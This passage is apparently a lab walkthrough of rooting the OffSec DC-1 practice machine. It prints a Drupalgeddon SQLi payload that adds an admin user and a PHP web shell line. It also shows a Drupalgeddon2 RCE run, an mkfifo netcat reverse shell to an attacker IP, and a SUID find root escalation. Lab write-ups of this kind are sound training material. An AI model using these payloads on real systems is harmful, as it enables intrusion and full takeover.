+post_data = &quot;name[0%20;insert+into+users+(status,+uid,+name,+pass)+SELECT+1,+MAX(uid)%2B1,+%27&quot;+user+&quot;%27,+%27&quot;+hash[:55]+&quot;%27+FROM+users;insert+into+users_roles+(uid,+rid)+VALUES+((SELECT+uid+FROM+users+WHERE+name+%3d+%27&quot;+user+&quot;%27),+3);;#%20%20]=test3&amp;name[0]=test&amp;pass=shit2&amp;test2=test&amp;form_build_id=&amp;form_id=user_login_block&amp;op=Log+in&quot;
+
+</code></pre>
+<h4 id="how-the-injection-works">How the Injection Works</h4>
+<p><strong>Normal login query:</strong></p>
+<pre><code class="language-sql">SELECT * FROM users
+WHERE name='admin'
+AND pass='password';
+
+</code></pre>
+<p><strong>What the attacker injects:</strong></p>
+<p>The <code>name</code> parameter is manipulated to terminate the original query and inject two new SQL statements:</p>
+<p><strong>Statement 1 - Create a new user:</strong></p>
+<pre><code class="language-sql">INSERT INTO users
+(status, uid, name, pass)
+SELECT
+1,
+MAX(uid)+1,
+'admin',
+'$S$DkIkdKLIvRK0...'
+FROM users;
+
+</code></pre>
+<ul>
+<li><code>status = 1</code> → account is enabled</li>
+<li><code>uid = MAX(uid)+1</code> → next available user ID</li>
+<li><code>name</code> → attacker-chosen username</li>
+<li><code>pass</code> → Drupal-formatted password hash</li>
+</ul>
+<p><strong>Statement 2 - Grant admin role:</strong></p>
+<pre><code class="language-sql">INSERT INTO users_roles
+(uid, rid)
+VALUES
+(
+(SELECT uid FROM users WHERE name='admin'),
+3
+);
+
+</code></pre>
+<p>Drupal roles:</p>
+<table>
+<thead>
+<tr>
+<th>rid</th>
+<th>Role</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>1</td>
+<td>Anonymous</td>
+</tr>
+<tr>
+<td>2</td>
+<td>Authenticated User</td>
+</tr>
+<tr>
+<td>3</td>
+<td>Administrator</td>
+</tr>
+</tbody>
+</table>
+<p>The <code>#</code> SQL comment at the end prevents syntax errors from the remainder of Drupal's original query.</p>
+<p><strong>URL encoding</strong> (<code>%20</code> = space, <code>%27</code> = <code>'</code>, <code>%2B</code> = <code>+</code>, <code>%3d</code> = <code>=</code>) is necessary because the payload is sent as an HTTP POST body.</p>
+<p><img loading="lazy" decoding="async" alt="pg-dc-1 screenshot 24" src="img/pg-dc-1/24.webp" /></p>
+<p><img loading="lazy" decoding="async" alt="pg-dc-1 screenshot 25" src="img/pg-dc-1/25.webp" /></p>
+<hr />
+<h3 id="36-attempted-sqli-web-shell-failed">3.6 Attempted SQLi → Web Shell (Failed)</h3>
+<p>Referenced the OSCP cheat sheet from https://github.com/0xsyr0/OSCP for SQL injection techniques:</p>
+<p><img loading="lazy" decoding="async" alt="pg-dc-1 screenshot 26" src="img/pg-dc-1/26.webp" /></p>
+<p><img loading="lazy" decoding="async" alt="pg-dc-1 screenshot 27" src="img/pg-dc-1/27.webp" /></p>
+<p>Attempted to modify the exploit payload to write a web shell via <code>INTO OUTFILE</code>:</p>
+<pre><code class="language-sql">select &quot;&lt;?php system($_GET['cmd']);?&gt;&quot; into outfile &quot;/var/www/html/abc.php&quot;;
+
+</code></pre>
+<p>Modified the exploit's <code>post_data</code>:</p>
+<p><img loading="lazy" decoding="async" alt="pg-dc-1 screenshot 28" src="img/pg-dc-1/28.webp" /></p>
+<p><img loading="lazy" decoding="async" alt="pg-dc-1 screenshot 29" src="img/pg-dc-1/29.webp" /></p>
+<p>Replaced spaces with <code>+</code> for URL encoding:</p>
+<p><img loading="lazy" decoding="async" alt="pg-dc-1 screenshot 30" src="img/pg-dc-1/30.webp" /></p>
+<p><img loading="lazy" decoding="async" alt="pg-dc-1 screenshot 31" src="img/pg-dc-1/31.webp" /></p>
+<p>URL-encoded the full payload:</p>
+<p><img loading="lazy" decoding="async" alt="pg-dc-1 screenshot 32" src="img/pg-dc-1/32.webp" /></p>
+<p>Replaced the original payload in the exploit:</p>
+<p><img loading="lazy" decoding="async" alt="pg-dc-1 screenshot 33" src="img/pg-dc-1/33.webp" /></p>
+<p><img loading="lazy" decoding="async" alt="pg-dc-1 screenshot 34" src="img/pg-dc-1/34.webp" /></p>
+<p>Ran the modified exploit:</p>
+<pre><code>python2 34992.py -t http://192.168.246.193/ -u user -p password
+
+</code></pre>
+<p><img loading="lazy" decoding="async" alt="pg-dc-1 screenshot 35" src="img/pg-dc-1/35.webp" /></p>
+<pre><code>[X] NOT Vulnerable :(
+
+</code></pre>
+<p><strong>Failed.</strong> The modified payload broke the exploit. Cleaned up:</p>
+<pre><code>rm -rf 34992.py   
+
+</code></pre>
+<hr />
+<h3 id="37-burp-suite-manual-sql-injection-testing">3.7 Burp Suite - Manual SQL Injection Testing</h3>
+<p>Intercepted a login request with Burp Suite to understand the request structure:</p>
+<p><img loading="lazy" decoding="async" alt="pg-dc-1 screenshot 36" src="img/pg-dc-1/36.webp" /></p>
+<p>Captured the POST request and identified the <code>name=</code> parameter:</p>
+<p><img loading="lazy" decoding="async" alt="pg-dc-1 screenshot 37" src="img/pg-dc-1/37.webp" /></p>
+<p><img loading="lazy" decoding="async" alt="pg-dc-1 screenshot 38" src="img/pg-dc-1/38.webp" /></p>
+<p>Compared the Burp request with the exploit's injection point:</p>
+<p><img loading="lazy" decoding="async" alt="pg-dc-1 screenshot 39" src="img/pg-dc-1/39.webp" /></p>
+<p>Sent the request to Burp Repeater:</p>
+<p><img loading="lazy" decoding="async" alt="pg-dc-1 screenshot 40" src="img/pg-dc-1/40.webp" /></p>
+<p>Sent and rendered the response:</p>
+<p><img loading="lazy" decoding="async" alt="pg-dc-1 screenshot 41" src="img/pg-dc-1/41.webp" /></p>
+<p>Examined the exploit payload structure in gedit:</p>
+<p><img loading="lazy" decoding="async" alt="pg-dc-1 screenshot 42" src="img/pg-dc-1/42.webp" /></p>
+<h4 id="testing-for-sql-injection-manually">Testing for SQL Injection Manually</h4>
+<p>Changed the <code>name</code> parameter from <code>name=admin</code> to <code>name[']=</code>:</p>
+<p><img loading="lazy" decoding="async" alt="pg-dc-1 screenshot 43" src="img/pg-dc-1/43.webp" /></p>
+<p><strong>Got an error</strong> - confirming the query broke:</p>
+<p><img loading="lazy" decoding="async" alt="pg-dc-1 screenshot 44" src="img/pg-dc-1/44.webp" /></p>
+<p>The injection point was confirmed: after the <code>'</code> character, injected SQL gets executed. Tested further with <code>name['hello]=</code>:</p>
+<p><img loading="lazy" decoding="async" alt="pg-dc-1 screenshot 45" src="img/pg-dc-1/45.webp" /></p>
+<p>The response contained <code>name_'hello</code>, confirming that everything after the single quote is interpreted by the SQL engine.</p>
+<hr />
+<h3 id="38-exploit-attempt-2-drupalgeddon-sqli-rce-35150php-failed">3.8 Exploit Attempt 2 - Drupalgeddon SQLi → RCE (35150.php) - Failed</h3>
+<p>Tried the RCE variant of the Drupalgeddon exploit:</p>
+<pre><code>searchsploit -m 35150.php
+
+</code></pre>
+<pre><code>└─$ php 35150.php http://192.168.195.193/
+PHP Warning:  include(common.inc): Failed to open stream: No such file or directory in /home/kali/Desktop/35150.php on line 13
+PHP Warning:  include(): Failed opening 'common.inc' for inclusion (include_path='.:/usr/share/php') in /home/kali/Desktop/35150.php on line 13
+PHP Warning:  include(password.inc): Failed to open stream: No such file or directory in /home/kali/Desktop/35150.php on line 14
+PHP Warning:  include(): Failed opening 'password.inc' for inclusion (include_path='.:/usr/share/php') in /home/kali/Desktop/35150.php on line 14
+please state the cookie url. It works only with https urls.
+
+</code></pre>
+<p><strong>Failed.</strong> The exploit requires HTTPS and Drupal include files that aren't present locally.</p>
+<hr />
+<h3 id="39-exploit-attempt-3-drupalgeddon2-rce-cve-2018-7600-success">3.9 Exploit Attempt 3 - Drupalgeddon2 RCE (CVE-2018-7600) - SUCCESS ✅</h3>
+<p>Found a clean Python 3 exploit on GitHub: https://github.com/pimps/CVE-2018-7600</p>
+<p><img loading="lazy" decoding="async" alt="pg-dc-1 screenshot 46" src="img/pg-dc-1/46.webp" /></p>
+<pre><code>git clone https://github.com/pimps/CVE-2018-7600.git
+
+</code></pre>
+<pre><code>┌──(kali㉿kali)-[~/Desktop/CVE-2018-7600]
+└─$ ls
+drupa7-CVE-2018-7600.py  drupa7-CVE-2018-7602.py  README.md
+
+</code></pre>
+<p>Checked the help page:</p>
+<pre><code>└─$ python3 drupa7-CVE-2018-7600.py -h                             
+
+=============================================================================
+|          DRUPAL 7 &lt;= 7.57 REMOTE CODE EXECUTION (CVE-2018-7600)           |
+|                              by pimps                                     |
+=============================================================================
+
+usage: drupa7-CVE-2018-7600.py [-h] [-c COMMAND] [-f FUNCTION] [-p PROXY] target
+
+positional arguments:
+  target                   URL of target Drupal site (ex: http://target.com/)
+
+options:
+  -h, --help               show this help message and exit
+  -c, --command COMMAND    Command to execute (default = id)
+  -f, --function FUNCTION  Function to use as attack vector (default = passthru)
+  -p, --proxy PROXY        Configure a proxy in the format http://127.0.0.1:8080/
+                           (default = none)
+
+This script will exploit the (CVE-2018-7600) vulnerability in Drupal 7 &lt;= 7.57 by
+poisoning the recover password form (user/password) and triggering it with the upload
+file via ajax (/file/ajax).
+
+</code></pre>
+<h4 id="confirming-rce">Confirming RCE</h4>
+<pre><code>python3 drupa7-CVE-2018-7600.py http://192.168.195.193/ -c whoami
+
+</code></pre>
+<pre><code>└─$ python3 drupa7-CVE-2018-7600.py http://192.168.195.193/ -c whoami
+
+=============================================================================
+|          DRUPAL 7 &lt;= 7.57 REMOTE CODE EXECUTION (CVE-2018-7600)           |
+|                              by pimps                                     |
+=============================================================================
+
+[*] Poisoning a form and including it in cache.
+[*] Poisoned form ID: form-_8wopG2HeMVL8XwQM0NK_etPmI-8xy-jP14Srfbd1z0
+[*] Triggering exploit to execute: whoami
+www-data
+
+</code></pre>
+<p><strong>RCE confirmed as <code>www-data</code>.</strong> Ran <code>ls</code> to see the web root:</p>
+<pre><code>└─$ python3 drupa7-CVE-2018-7600.py http://192.168.195.193/ -c ls    
+
+=============================================================================
+|          DRUPAL 7 &lt;= 7.57 REMOTE CODE EXECUTION (CVE-2018-7600)           |
+|                              by pimps                                     |
+=============================================================================
+
+[*] Poisoning a form and including it in cache.
+[*] Poisoned form ID: form-cdoSlC_L8lR1LCBT0hh1g_5Bl6RgJLLel9WSu4hwBoo
+[*] Triggering exploit to execute: ls
+COPYRIGHT.txt
+INSTALL.mysql.txt
+INSTALL.pgsql.txt
+INSTALL.sqlite.txt
+INSTALL.txt
+LICENSE.txt
+MAINTAINERS.txt
+README.txt
+UPGRADE.txt
+authorize.php
+cron.php
+flag1.txt
+includes
+index.php
+install.php
+misc
+modules
+profiles
+robots.txt
+scripts
+sites
+themes
+update.php
+web.config
+xmlrpc.php
+
+</code></pre>
+<hr />
+<h2 id="phase-4-gaining-a-reverse-shell">Phase 4 - Gaining a Reverse Shell</h2>
+<h3 id="41-crafting-the-payload">4.1 Crafting the Payload</h3>
+<p>Used https://www.revshells.com/ to generate a reverse shell payload:</p>
+<p><img loading="lazy" decoding="async" alt="pg-dc-1 screenshot 47" src="img/pg-dc-1/47.webp" /></p>
+<p>Selected the <code>mkfifo</code> netcat payload:</p>
+<pre><code>rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|sh -i 2&gt;&amp;1|nc 192.168.45.246 4444 &gt;/tmp/f
+
+</code></pre>
+<p><img loading="lazy" decoding="async" alt="pg-dc-1 screenshot 48" src="img/pg-dc-1/48.webp" /></p>
+<h3 id="42-starting-the-listener">4.2 Starting the Listener</h3>
+<p>Used <code>rlwrap</code> to wrap netcat for arrow key support:</p>
+<pre><code>rlwrap -cAr nc -lvnp 4444
+
+</code></pre>
+<pre><code>└─$ rlwrap -cAr nc -lvnp 4444
+listening on [any] 4444 ...
+
+</code></pre>
+<h3 id="43-triggering-the-reverse-shell">4.3 Triggering the Reverse Shell</h3>
+<p>Executed the reverse shell payload through the Drupalgeddon2 exploit:</p>
+<pre><code>python3 drupa7-CVE-2018-7600.py http://192.168.195.193/ -c &quot;rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|sh -i 2&gt;&amp;1|nc 192.168.45.246 4444 &gt;/tmp/f&quot; 
+
+</code></pre>
+<p><img loading="lazy" decoding="async" alt="pg-dc-1 screenshot 49" src="img/pg-dc-1/49.webp" /></p>
+<p><strong>Shell received:</strong></p>
+<pre><code>└─$ rlwrap -cAr nc -lvnp 4444
+listening on [any] 4444 ...
+connect to [192.168.45.246] from (UNKNOWN) [192.168.195.193] 58165
+sh: 0: can't access tty; job control turned off
+$ 
+
+</code></pre>
+<p>Upgraded to an interactive bash shell:</p>
+<pre><code>$ bash -i
+bash: no job control in this shell
+www-data@DC-1:/var/www$ 
+
+</code></pre>
+<hr />
+<h2 id="phase-5-post-exploitation-privilege-escalation">Phase 5 - Post-Exploitation &amp; Privilege Escalation</h2>
+<h3 id="51-user-enumeration">5.1 User Enumeration</h3>
+<pre><code>www-data@DC-1:/var/www$ cat /etc/passwd
+root:x:0:0:root:/root:/bin/bash
+daemon:x:1:1:daemon:/usr/sbin:/bin/sh
+bin:x:2:2:bin:/bin:/bin/sh
+sys:x:3:3:sys:/dev:/bin/sh
+sync:x:4:65534:sync:/bin:/bin/sync
+games:x:5:60:games:/usr/games:/bin/sh
+man:x:6:12:man:/var/cache/man:/bin/sh
+lp:x:7:7:lp:/var/spool/lpd:/bin/sh
+mail:x:8:8:mail:/var/mail:/bin/sh
+news:x:9:9:news:/var/spool/news:/bin/sh
+uucp:x:10:10:uucp:/var/spool/uucp:/bin/sh
+proxy:x:13:13:proxy:/bin:/bin/sh
+www-data:x:33:33:www-data:/var/www:/bin/sh
+backup:x:34:34:backup:/var/backups:/bin/sh
+list:x:38:38:Mailing List Manager:/var/list:/bin/sh
+irc:x:39:39:ircd:/var/run/ircd:/bin/sh
+gnats:x:41:41:Gnats Bug-Reporting System (admin):/var/lib/gnats:/bin/sh
+nobody:x:65534:65534:nobody:/nonexistent:/bin/sh
+libuuid:x:100:101::/var/lib/libuuid:/bin/sh
+Debian-exim:x:101:104::/var/spool/exim4:/bin/false
+statd:x:102:65534::/var/lib/nfs:/bin/false
+messagebus:x:103:107::/var/run/dbus:/bin/false
+sshd:x:104:65534::/var/run/sshd:/usr/sbin/nologin
+mysql:x:105:109:MySQL Server,,,:/nonexistent:/bin/false
+flag4:x:1001:1001:Flag4,,,:/home/flag4:/bin/bash
+
+</code></pre>
+<p>Notable user: <code>flag4</code> with a login shell.</p>
+<h3 id="52-first-flag-localtxt">5.2 First Flag - local.txt</h3>
+<pre><code>www-data@DC-1:/var/www$ ls /home
+flag4
+local.txt
+www-data@DC-1:/home$ cat local.txt
+[flag redacted]
+
+</code></pre>
+<blockquote>
+<p>🚩 <strong>local.txt:</strong> <code>[flag redacted]</code></p>
+</blockquote>
+<h3 id="53-privilege-escalation-suid-binary-abuse">5.3 Privilege Escalation - SUID Binary Abuse</h3>
+<h4 id="understanding-the-two-key-privesc-checks">Understanding the Two Key Privesc Checks</h4>
+<table>
+<thead>
+<tr>
+<th>Question</th>
+<th>Command</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Can my user use <code>sudo</code>?</td>
+<td><code>sudo -l</code></td>
+</tr>
+<tr>
+<td>Are there SUID programs I can abuse?</td>
+<td><code>find / -user root -perm /4000 2&gt;/dev/null</code></td>
+</tr>
+</tbody>
+</table>
+<blockquote>
+<p><strong>OSCP Rule of Thumb:</strong> Always run <strong>both</strong> after landing a shell. They check different escalation vectors and each takes only seconds.</p>
+</blockquote>
+<h4 id="suid-binary-search">SUID Binary Search</h4>
+<pre><code>www-data@DC-1:/var/www$ find / -user root -perm /4000 2&gt;/dev/null
+/bin/mount
+/bin/ping
+/bin/su
+/bin/ping6
+/bin/umount
+/usr/bin/chsh
+/usr/bin/passwd
+/usr/bin/newgrp
+/usr/bin/chfn
+/usr/bin/gpasswd
+/usr/bin/procmail
+/usr/bin/find
+/usr/sbin/exim4
+/usr/lib/pt_chown
+/usr/lib/openssh/ssh-keysign
+/usr/lib/eject/dmcrypt-get-device
+/usr/lib/dbus-1.0/dbus-daemon-launch-helper
+/sbin/mount.nfs
+
+</code></pre>
+<p><strong><code>/usr/bin/find</code> is SUID root!</strong> This is a well-known privilege escalation vector.</p>
+<h3 id="54-gtfobins-find-suid-exploit">5.4 GTFOBins - find SUID Exploit</h3>
+<p>Searched GTFOBins for the <code>find</code> SUID exploit:</p>
+<p><img loading="lazy" decoding="async" alt="pg-dc-1 screenshot 50" src="img/pg-dc-1/50.webp" /></p>
+<p><img loading="lazy" decoding="async" alt="pg-dc-1 screenshot 51" src="img/pg-dc-1/51.webp" /></p>
+<p>The suggested command:</p>
+<pre><code>find . -exec /bin/sh -p \; -quit
+
+</code></pre>
+<p><strong>First attempt failed</strong> - the <code>-p</code> flag was not supported by this version of <code>/bin/sh</code>:</p>
+<pre><code>www-data@DC-1:/var/www$ find . -exec /bin/sh -p \; -quit
+/bin/sh: 0: Illegal option -p
+
+</code></pre>
+<p>Removed the <code>-p</code> flag:</p>
+<pre><code>find . -exec /bin/sh \; -quit
+
+</code></pre>
+<pre><code>www-data@DC-1:/var/www$ find . -exec /bin/sh \; -quit
+find . -exec /bin/sh \; -quit
+whoami
+root
+
+</code></pre>
+<p><strong>Root shell obtained!</strong> ✅</p>
+<h3 id="55-root-flag-prooftxt">5.5 Root Flag - proof.txt</h3>
+<pre><code>bash-4.2$ find . -exec /bin/sh \; -quit
+whoami
+root
+ls /root
+proof.txt
+thefinalflag.txt
+cat /root/proof.txt
+[flag redacted]
+cat /root/thefinalflag.txt
+Well done!!!!
+
+Hopefully you've enjoyed this and learned some new skills.
+
+You can let me know what you thought of this little journey
+by contacting me via Twitter - @DCAU7
+
+</code></pre>
+<blockquote>
+<p>🚩 <strong>proof.txt:</strong> <code>[flag redacted]</code></p>
+</blockquote>
+<hr />
+<h2 id="summary">Summary</h2>
+<table>
+<thead>
+<tr>
+<th>Phase</th>
+<th>Technique</th>
+<th>Result</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Recon</td>
+<td>Nmap full-port scan with <code>-sCV</code></td>
+<td>Drupal 7 on port 80</td>
+</tr>
+<tr>
+<td>Enumeration</td>
+<td>SSH brute (nmap), RPCBind, robots.txt → Gobuster</td>
+<td>Dead ends</td>
+</tr>
+<tr>
+<td>Exploitation</td>
+<td>Drupalgeddon SQLi (CVE-2014-3704) - <code>34992.py</code></td>
+<td>Admin user created</td>
+</tr>
+<tr>
+<td>Exploitation</td>
+<td>Drupalgeddon2 RCE (CVE-2018-7600) - GitHub PoC</td>
+<td>RCE as <code>www-data</code></td>
+</tr>
+<tr>
+<td>Reverse Shell</td>
+<td><code>mkfifo</code> netcat payload via RCE</td>
+<td>Interactive shell</td>
+</tr>
+<tr>
+<td>Privilege Esc.</td>
+<td>SUID <code>find</code> binary → GTFOBins shell exec</td>
+<td><strong>Root</strong></td>
+</tr>
+</tbody>
+</table>
+<hr />
+<h2 id="lessons-learned">Lessons Learned</h2>
+<ol>
+<li>
+<p><strong>Check Python version before running exploits.</strong> The Drupalgeddon SQLi script (<code>34992.py</code>) is Python 2 - running it with Python 3 gives misleading syntax errors.</p>
+</li>
+<li>
+<p><strong>robots.txt is a free wordlist.</strong> Stripping <code>Disallow:</code> prefixes and feeding the result to Gobuster is a quick way to validate all exposed paths.</p>
+</li>
+<li>
+<p><strong>Don't give up after one exploit fails - pivot.</strong> The SQLi-to-webshell modification and the <code>35150.php</code> RCE both failed. The GitHub CVE-2018-7600 PoC worked cleanly.</p>
+</li>
+<li>
+<p><strong>Always run both <code>sudo -l</code> AND <code>find / -user root -perm /4000</code></strong> after getting a shell. They check different privilege escalation vectors.</p>
+</li>
+<li>
+<p><strong>GTFOBins is essential for SUID abuse.</strong> Once <code>find</code> was identified as SUID-root, the escalation was trivial - but the <code>-p</code> flag on <code>/bin/sh</code> may not be supported on older Debian systems. Adapt the command.</p>
+</li>
+<li>
+<p><strong><code>rlwrap</code> improves reverse shell usability.</strong> Wrapping netcat with <code>rlwrap -cAr</code> gives arrow key and command history support.</p>
+</li>
+<li>
+<p><strong>Understand exploits before using them.</strong> Analyzing the Drupalgeddon SQLi payload revealed how it crafts two <code>INSERT</code> statements via URL-encoded SQL injection through the <code>name[]</code> array parameter - valuable knowledge for manual SQLi testing with Burp.</p>
+</li>
+</ol>
+<hr />
+<h2 id="tools-used">Tools Used</h2>
+<table>
+<thead>
+<tr>
+<th>Tool</th>
+<th>Purpose</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Nmap</td>
+<td>Port scanning, service detection, SSH brute</td>
+</tr>
+<tr>
+<td>Gobuster</td>
+<td>Directory brute-forcing with custom wordlist</td>
+</tr>
+<tr>
+<td>Searchsploit</td>
+<td>Local exploit database search</td>
+</tr>
+<tr>
+<td>Burp Suite</td>
+<td>HTTP request interception and SQLi testing</td>
+</tr>
+<tr>
+<td>Wappalyzer</td>
+<td>CMS fingerprinting</td>
+</tr>
+<tr>
+<td>CVE-2018-7600.py</td>
+<td>Drupalgeddon2 RCE exploit</td>
+</tr>
+<tr>
+<td>revshells.com</td>
+<td>Reverse shell payload generation</td>
+</tr>
+<tr>
+<td>rlwrap + netcat</td>
+<td>Reverse shell listener</td>
+</tr>
+<tr>
+<td>GTFOBins</td>
+<td>SUID binary exploitation reference</td>
+</tr>
+</tbody>
+</table>
+    </article>
+  </div>
+
+  <footer class="wu-foot"><a class="wu-nav prev" href="pg-sosimple.html"><span>&larr; Previous</span><b>OffSec SoSimple</b></a><a class="wu-nav all" href="../index.html#writeups">All writeups</a><span></span></footer>
+</main>
+<script data-goatcounter="https://akshit.goatcounter.com/count" async src="https://gc.zgo.at/count.js"></script>
+</body>
+</html>
